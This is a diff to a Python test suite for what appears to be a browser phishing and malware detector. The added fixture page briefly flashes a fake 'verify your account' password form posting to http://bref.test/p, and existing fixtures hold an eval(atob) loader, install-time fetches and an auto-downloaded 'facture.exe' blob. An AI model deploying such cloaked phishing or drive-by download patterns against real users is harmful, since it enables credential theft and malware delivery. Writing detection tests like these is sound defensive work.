@@ -45,6 +45,11 @@ document.getElementById("c").attachShadow({mode: "closed"}).innerHTML = """ + FO
     "/lib.js": "eval(atob('Mg=='))",
     "/partage.js": "fetch('http://partage.test:9000/x', {mode: 'no-cors'})",
     "/service.js": "oninstall = e => e.waitUntil(fetch('http://service.test:9000/x', {mode: 'no-cors'}))",
+    "/ephemere": """<!doctype html><title>Ephemere</title><p>Une page ordinaire</p><div id="h"></div><script>
+const h = document.getElementById("h");
+setTimeout(() => { h.innerHTML = "<p>verify your acc" + "ount</p><fo" + "rm action='http://bref.test/p'><input type='pass"
+  + "word'></form>"; setTimeout(() => { h.innerHTML = ""; }, 1300); }, 700)</script>""",
+    "/apres": "<!doctype html><title>Apres</title><p>Une autre page, sans rien de tout cela</p>",
     "/remise": """<!doctype html><title>Remise</title><script>setTimeout(() => {
 const a = document.createElement("a"); a.download = "facture.exe";
 a.href = URL.createObjectURL(new Blob([new Uint8Array([77, 90, 1])])); document.body.append(a); a.click(); }, 500)
@@ -138,6 +143,11 @@ def results(tmp_path_factory) -> dict[str, dict]:
             time.sleep(5)
             out[f"live-{page}"] = ask("GET", "/live")
         out["session"] = ask("POST", "/capture", "{}")["result"]
+        for page in ("ephemere", "apres"):
+            ask("POST", "/goto", json.dumps({"url": f"http://localhost:9000/{page}"}))
+            time.sleep(4)
+            out[f"live-{page}"] = ask("GET", "/live")
+            out[f"session-{page}"] = ask("POST", "/capture", "{}")["result"]
         return out
 
     _run("network", "create", net, check=True)
@@ -200,3 +210,14 @@ def test_the_live_panel_shows_the_closed_forms_of_the_page_and_of_its_frame(resu
     forms = {f["action"]: f.get("source") for f in results["live-piege"]["forms"]}
     assert forms["http://ombre-fermee.test/p"] == "shadow-dom"
     assert forms["http://ombre-du-cadre.test/p"] == "http://localhost:9000/cadre"
+
+
+def test_a_session_remembers_what_was_shown_for_a_while(results):
+    live, saved = results["live-ephemere"], results["session-ephemere"]
+    assert live["verdict"] == saved["verdict"] == "malicious"
+    assert [f["action"] for f in live["forms"]] == [f["action"] for f in saved["dom"]["forms"]] == ["http://bref.test/p"]
+
+
+def test_what_the_previous_address_showed_is_not_held_against_the_next(results):
+    assert results["live-apres"]["forms"] == results["session-apres"]["dom"]["forms"] == []
+    assert "malicious" not in (results["live-apres"]["verdict"], results["session-apres"]["verdict"])
